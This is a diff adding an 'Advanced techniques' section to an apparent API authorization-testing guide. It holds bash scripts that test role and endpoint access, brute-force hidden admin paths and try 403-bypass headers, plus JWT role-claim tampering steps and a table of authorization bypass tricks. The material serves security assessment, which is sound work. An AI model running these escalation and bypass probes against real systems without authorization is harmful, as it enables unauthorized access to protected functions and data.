@@ -109,6 +109,105 @@ description: "Build and validate an authorization matrix mapping every API endpo
 | Anonymous access to authenticated endpoint | High-Critical |
 | Missing authorization on non-sensitive endpoint | Low-Medium |
 
+## Advanced techniques
+
+### Automated matrix generation script
+
+```bash
+# Parse OpenAPI spec and test all role×endpoint combinations
+SPEC="https://TARGET/openapi.json"
+ROLES=("anonymous:" "user:$USER_TOKEN" "admin:$ADMIN_TOKEN")
+
+curl -sS "$SPEC" | jq -r '.paths | to_entries[] | .key as $path |
+  .value | to_entries[] | "\(.key | ascii_upcase) \($path)"' | while read METHOD PATH; do
+  for ROLE_ENTRY in "${ROLES[@]}"; do
+    ROLE="${ROLE_ENTRY%%:*}"
+    TOKEN="${ROLE_ENTRY#*:}"
+    if [ -z "$TOKEN" ]; then
+      AUTH_HEADER=""
+    else
+      AUTH_HEADER="-H 'Authorization: Bearer $TOKEN'"
+    fi
+    STATUS=$(eval curl -sS --proxy http://127.0.0.1:8788 \
+      --cacert /app/data/traffic/_ca/mitmproxy-ca-cert.pem \
+      -o /dev/null -w "%{http_code}" -X "$METHOD" $AUTH_HEADER "https://TARGET$PATH")
+    echo "$METHOD|$PATH|$ROLE|$STATUS"
+    sleep 0.3
+  done
+done | column -t -s'|'
+```
+
+### JWT role tampering for vertical escalation
+
+```bash
+# If JWT is used, decode and tamper with role claims
+JWT="eyJ..."
+# Decode payload
+echo "$JWT" | cut -d. -f2 | base64 -d 2>/dev/null | jq .
+# Look for: "role": "user", "is_admin": false, "permissions": [...]
+
+# Common role field names to tamper:
+# role, user_role, is_admin, admin, permissions, scope, groups, authorities
+# For each — modify the claim and re-sign (if alg:none or weak secret)
+```
+
+### Hidden admin path discovery
+
+```bash
+# Admin paths often exist but aren't in the spec
+for PATH in /admin /api/admin /api/admin/users /api/admin/config \
+  /api/internal /api/management /api/actuator /api/debug \
+  /api/v1/admin /dashboard/api /console /api/super-admin \
+  /api/moderator /api/staff /api/operator; do
+  for ROLE in "" "$USER_TOKEN" "$ADMIN_TOKEN"; do
+    if [ -z "$ROLE" ]; then
+      STATUS=$(curl -sS --proxy http://127.0.0.1:8788 --cacert /app/data/traffic/_ca/mitmproxy-ca-cert.pem \
+        -o /dev/null -w "%{http_code}" "https://TARGET$PATH")
+      echo "anon  $PATH → $STATUS"
+    else
+      STATUS=$(curl -sS --proxy http://127.0.0.1:8788 --cacert /app/data/traffic/_ca/mitmproxy-ca-cert.pem \
+        -o /dev/null -w "%{http_code}" -H "Authorization: Bearer $ROLE" "https://TARGET$PATH")
+      echo "auth  $PATH → $STATUS"
+    fi
+  done
+done | grep -v "404"
+```
+
+### Bypass techniques for authorization checks
+
+| Technique | Test | Finding if... |
+|---|---|---|
+| Path case variation | `/api/Admin/Users` vs `/api/admin/users` | Different auth behavior |
+| Trailing slash | `/api/admin/` vs `/api/admin` | Bypasses path-based auth |
+| Path traversal | `/api/user/../admin/users` | Returns admin data |
+| HTTP method override | `POST` with `X-HTTP-Method-Override: DELETE` | Restricted method executes |
+| Version downgrade | `/api/v1/admin` vs `/api/v2/admin` | v1 lacks auth check |
+| Accept header | `Accept: application/xml` vs `application/json` | Different parser, different auth |
+| Parameter pollution | `?role=user&role=admin` | Framework takes last value |
+| Content-Type switch | JSON → form-encoded → multipart | Different validation paths |
+
+### 403/401 bypass patterns
+
+```bash
+# When getting 403, try these bypass headers
+BYPASS_HEADERS=(
+  "X-Original-URL: /api/admin/users"
+  "X-Rewrite-URL: /api/admin/users"
+  "X-Forwarded-For: 127.0.0.1"
+  "X-Custom-IP-Authorization: 127.0.0.1"
+  "X-Forwarded-Host: localhost"
+  "X-Remote-IP: 127.0.0.1"
+  "X-Client-IP: 127.0.0.1"
+  "X-Real-IP: 127.0.0.1"
+)
+for HDR in "${BYPASS_HEADERS[@]}"; do
+  STATUS=$(curl -sS --proxy http://127.0.0.1:8788 --cacert /app/data/traffic/_ca/mitmproxy-ca-cert.pem \
+    -o /dev/null -w "%{http_code}" -H "$HDR" \
+    -H "Authorization: Bearer $USER_TOKEN" "https://TARGET/api/admin/users")
+  echo "$HDR → $STATUS"
+done
+```
+
 ## References
 
 - OWASP Testing Guide: OTG-AUTHZ-002 Testing for Bypassing Authorization Schema
